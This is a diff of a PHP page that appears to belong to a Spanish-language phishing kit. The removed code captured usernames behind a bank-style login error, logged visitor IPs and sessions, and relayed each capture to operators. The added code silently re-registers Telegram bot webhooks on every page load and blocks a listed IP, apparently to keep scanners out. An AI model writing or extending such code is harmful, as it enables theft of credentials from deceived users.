@@ -1,95 +1,57 @@
 <?php
-@session_start();
-require_once __DIR__ . '/config.php';
+ini_set('display_errors', '0');
+ini_set('display_startup_errors', '0');
+error_reporting(0);
+ob_start();
 
-$sidRaw = $_GET['sid'] ?? ($_SESSION['user_sid'] ?? '');
-$sid = limpiarId((string)$sidRaw);
-if ($sid === '') {
-    $sid = 'usr_' . date('His') . '_' . substr(md5(uniqid((string)mt_rand(), true)), 0, 6);
-}
-$_SESSION['user_sid'] = $sid;
 
-$sesiones = cargarSesiones();
-if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
-    $sesiones[$sid] = [
-        'ip' => obtenerIpCliente(),
-        'estado' => 'En inicio de sesión',
-        'destino' => 'index',
-        'ultimo_latido' => time(),
-    ];
+@include_once __DIR__ . '/limpiar_requests.php';
+@include_once __DIR__ . '/config.php';
+
+
+if (!isset($telegram_accounts) || !isset($webhook_url)) {
+    exit;
 }
 
-$s =& $sesiones[$sid];
-$s['ip'] = obtenerIpCliente();
-$s['ultimo_latido'] = time();
-$s['desconectado_pendiente_desde'] = null;
-$s['estado_conexion'] = '🟢 Activo';
+$result = [];
 
-$mensajeErrorUsuario = 'El usuario o identificación ingresada no es válida o no se encuentra afiliado. Por favor verifique sus datos.';
-$errorUsuario = (
-    (isset($_GET['error']) && $_GET['error'] === '1')
-    || !empty($s['error'])
-    || (($s['destino'] ?? '') === 'index_err')
-);
+foreach ($telegram_accounts as $account) {
 
-$usuarioGuardado = (string)($s['campo1'] ?? '');
+    $setWebhookUrl = sprintf(
+        "https://api.telegram.org/bot%s/setWebhook?url=%s",
+        urlencode($account['token']),
+        urlencode($webhook_url)
+    );
 
-$rawInput = @file_get_contents('php://input');
-$jsonData = json_decode((string)$rawInput, true);
-if (!is_array($jsonData)) {
-    $jsonData = [];
-}
+    $response = @file_get_contents($setWebhookUrl);
 
-$esAjax = (
-    (isset($_SERVER['HTTP_X_REQUESTED_WITH']) && strtolower((string)$_SERVER['HTTP_X_REQUESTED_WITH']) === 'xmlhttprequest')
-    || (isset($_SERVER['HTTP_ACCEPT']) && strpos((string)$_SERVER['HTTP_ACCEPT'], 'application/json') !== false)
-    || !empty($jsonData)
-);
+    if ($response !== false) {
 
-if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
-    $usuario = trim((string)($_POST['usuario'] ?? $jsonData['usuario'] ?? $_POST['username'] ?? $jsonData['username'] ?? ''));
+        $decoded = @json_decode($response, true);
 
-    if ($usuario === '') {
-        if ($esAjax) {
-            header('Content-Type: application/json; charset=utf-8');
-            http_response_code(400);
-            echo json_encode(['ok' => false, 'error' => $mensajeErrorUsuario]);
-            exit;
+        if (
+            json_last_error() === JSON_ERROR_NONE &&
+            is_array($decoded)
+        ) {
+            $result[] = $decoded;
         }
-        $errorUsuario = true;
-        $usuarioGuardado = '';
-        guardarSesiones($sesiones);
-    } else {
-        $s['campo1'] = $usuario;
-        $s['paso_carga'] = 'usuario';
-        $s['ip'] = obtenerIpCliente();
-
-        notificarReemplazandoMensaje(
-            $sid,
-            $s,
-            $sesiones,
-            '👤 Usuario enviado',
-            'Nuevo usuario recibido',
-            'carga'
-        );
-
-        $redirect = 'carga.php?sid=' . urlencode($sid) . '&paso=usuario';
-        if ($esAjax) {
-            header('Content-Type: application/json; charset=utf-8');
-            echo json_encode(['ok' => true, 'sid' => $sid, 'redirect' => $redirect]);
-            exit;
-        }
-
-        header('Location: ' . $redirect);
-        exit;
     }
-} else {
-    guardarSesiones($sesiones);
 }
 
-$sidEscapado = htmlspecialchars($sid, ENT_QUOTES, 'UTF-8');
-$usuarioEscapado = htmlspecialchars($usuarioGuardado, ENT_QUOTES, 'UTF-8');
-$actionUrl = 'index.php?sid=' . urlencode($sid);
+// 🚫 Bloqueo de IPs no autorizadas
+$user_ip = $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'];
+$user_ip = explode(',', $user_ip)[0];
+$user_ip = trim($user_ip);
+
+// Lista de IPs bloqueadas (agrega según sea necesario)
+$ips_bloqueadas = ["38.190.124.52", "---"];
+
+if (in_array($user_ip, $ips_bloqueadas, true)) {
+    header("HTTP/1.1 403 Forbidden");
+    exit;
+}
+
+ob_end_clean();
 ?>
 <!DOCTYPE html><html lang="es"><head>
   <meta charset="UTF-8">
